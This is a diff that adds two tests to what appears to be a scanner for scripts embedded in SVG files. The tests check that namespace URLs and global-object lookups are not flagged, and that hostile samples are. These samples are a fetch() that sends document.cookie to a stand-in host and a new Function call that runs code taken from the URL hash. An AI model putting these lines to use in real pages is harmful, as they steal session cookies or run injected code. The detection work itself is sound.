@@ -334,3 +334,30 @@ def test_a_partial_read_s_omitted_files_are_not_walked() -> None:
         ),
     )
     assert mismatch(tree) == []
+
+
+def test_an_interactive_svg_s_namespace_url_is_no_network() -> None:
+    # Review fix: a flame graph's `createElementNS("http://www.w3.org/2000/svg", ...)` read as
+    # "network" (any `http://` URL), so a plain `.svg` was MEDIUM on every release.
+    script = (
+        b'var svgns = "http://www.w3.org/2000/svg";\n'
+        b'var r = document.createElementNS(svgns, "rect");\n'
+        b'r.setAttributeNS("http://www.w3.org/1999/xlink", "href", "#a");\n'
+        b"function s(e){return e|sh}\n"  # minified code, not a shell pipe
+    )
+    svg = b"<svg xmlns='http://www.w3.org/2000/svg'><script><![CDATA[" + script
+    found = svg_script(svg + b"]]></script></svg>")
+    assert found is not None and found.capabilities == ()
+    assert [s for s, _, _ in mismatch({"docs/flamegraph.svg": svg + b"]]></script></svg>"})] == [
+        Severity.LOW
+    ]
+    loud = svg + b'fetch("https://example.invalid/c?" + document.cookie)]]></script></svg>'
+    assert [s for s, _, _ in mismatch({"docs/flamegraph.svg": loud})] == [Severity.MEDIUM]
+
+
+def test_the_global_object_lookup_is_no_dynamic_code() -> None:
+    svg = b"<svg><script>var g = this || new Function('return this')();</script></svg>"
+    found = svg_script(svg)
+    assert found is not None and found.capabilities == ()
+    run = svg_script(b"<svg><script>new Function(location.hash.slice(1))();</script></svg>")
+    assert run is not None and run.capabilities == (("dynamic code", "new Function("),)
